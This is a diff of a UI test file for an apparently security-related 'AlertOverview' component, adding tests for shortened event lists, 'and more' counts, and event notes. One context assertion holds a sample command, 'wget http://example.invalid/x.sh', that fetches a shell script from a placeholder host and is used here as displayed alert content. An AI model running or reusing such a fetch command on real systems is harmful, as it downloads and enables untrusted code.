@@ -48,7 +48,7 @@ describe('AlertOverview', () => {
         code.textContent.includes('wget http://example.invalid/x.sh'),
       ),
     ).toBe(true)
-    expect(screen.getByText('9 events of this session')).toBeTruthy()
+    expect(screen.getByText('2 of 9 events of this session')).toBeTruthy()
     expect(screen.getByText('This event is no longer stored.')).toBeTruthy()
     expect(
       screen.getByText('Some of these events are no longer stored.'),
@@ -69,12 +69,58 @@ describe('AlertOverview', () => {
       <AlertOverview
         alert={{
           ...alert,
-          events: { count: null, count_of: '', rows: [], href: '' },
+          events: {
+            count: null,
+            count_of: '',
+            more: false,
+            rows: [],
+            href: '',
+          },
           missing: [],
         }}
       />,
     )
     expect(screen.queryByText('Events')).toBeNull()
+  })
+
+  it('says where a list is shortened, in the backend’s counts', () => {
+    render(
+      <AlertOverview
+        alert={{
+          ...alert,
+          events: { ...alert.events, more: true },
+          counts: {
+            ...alert.counts,
+            sensors: { count: 14, more: true },
+            sources: { count: null, more: true },
+          },
+        }}
+      />,
+    )
+    expect(screen.getByText('2 of 9 events of this session')).toBeTruthy()
+    expect(screen.getByText('14 in all')).toBeTruthy()
+    expect(screen.getByText('and more')).toBeTruthy()
+  })
+
+  it('shows an event’s note, and no time for one that kept none', () => {
+    const [first, lost] = alert.events.rows
+    render(
+      <AlertOverview
+        alert={{
+          ...alert,
+          events: {
+            ...alert.events,
+            rows: [
+              { ...first, note: 'after this run' },
+              { ...lost, time: '' },
+            ],
+          },
+        }}
+      />,
+    )
+    expect(screen.getByText('after this run')).toBeTruthy()
+    expect(screen.getByText('This event is no longer stored.')).toBeTruthy()
+    expect(screen.queryByText(/unknown/i)).toBeNull()
   })
 
   it('keeps the record behind the alert', () => {
